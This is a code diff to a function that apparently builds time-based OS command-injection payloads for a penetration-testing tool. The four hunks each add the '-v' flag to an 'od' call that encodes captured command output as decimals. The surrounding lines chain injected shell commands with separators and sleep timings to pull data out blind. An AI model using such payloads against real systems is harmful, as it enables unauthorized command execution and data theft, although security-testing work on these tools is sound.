@@ -195,7 +195,7 @@ def cmd_execution(separator, cmd, j, OUTPUT_TEXTFILE, timesec, http_request_meth
                 settings.RANDOM_VAR_GENERATOR + "1=${#" + settings.RANDOM_VAR_GENERATOR + "}" + separator +
                 "sleep $((" + str(timesec) + "*(" + str(j) + arith_operator + settings.RANDOM_VAR_GENERATOR + "1)))" + separator +
                 # Transform to ASCII
-                settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + "od -A n -t u1 <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX + separator +
+                settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + "od -v -A n -t u1 <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX + separator +
                 checks.print_words("$" + settings.RANDOM_VAR_GENERATOR + "1") + " >" + OUTPUT_TEXTFILE
                 )
     elif separator in ("&", "&&", settings.PIPE_SEPARATOR) and checks.substitution_nests():
@@ -207,7 +207,7 @@ def cmd_execution(separator, cmd, j, OUTPUT_TEXTFILE, timesec, http_request_meth
       measured = (settings.CMD_SUB_PREFIX + cmd + settings.FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX +
                   settings.CMD_SUB_PREFIX + checks.print_value("\"" + settings.CMD_SUB_PREFIX + file_text(OUTPUT_TEXTFILE) + settings.CMD_SUB_SUFFIX + "\"") + settings.FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX +
                   settings.CMD_SUB_PREFIX + "cat " + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX)
-      to_decimals = (settings.CMD_SUB_PREFIX + checks.print_words(settings.CMD_SUB_PREFIX + "od -A n -t u1 <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX) +
+      to_decimals = (settings.CMD_SUB_PREFIX + checks.print_words(settings.CMD_SUB_PREFIX + "od -v -A n -t u1 <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX) +
                      settings.FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX)
       payload = (separator +
                 tb_payloads._timed_comparison(timesec, j, tb_payloads._length_arg_expr(measured), arith_operator) +
@@ -223,7 +223,7 @@ def cmd_execution(separator, cmd, j, OUTPUT_TEXTFILE, timesec, http_request_meth
                 "[ " + str(j) + " " + operator + " ${" + settings.RANDOM_VAR_GENERATOR + "1} ]&&" +
                 "sleep " + str(timesec) + "&&" +
                 # Transform to ASCII
-                settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + "od -A n -t u1 <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX + "&&" +
+                settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + "od -v -A n -t u1 <" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX + "&&" +
                 checks.print_words("$" + settings.RANDOM_VAR_GENERATOR + "1") + " >" + OUTPUT_TEXTFILE
                 )
 
@@ -240,7 +240,7 @@ def cmd_execution(separator, cmd, j, OUTPUT_TEXTFILE, timesec, http_request_meth
                 "[ " + str(j) + " " + operator + " ${" + settings.RANDOM_VAR_GENERATOR + "1} ]" + separator +
                 "sleep " + str(timesec) + separator +
                 # Transform to ASCII
-                settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + "od -A n -t u1<" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX + separator +
+                settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + "od -v -A n -t u1<" + OUTPUT_TEXTFILE + settings.CMD_SUB_SUFFIX + separator +
                 checks.print_words("$" + settings.RANDOM_VAR_GENERATOR + "1") + settings.FILE_WRITE_OPERATOR + OUTPUT_TEXTFILE
                 )
 
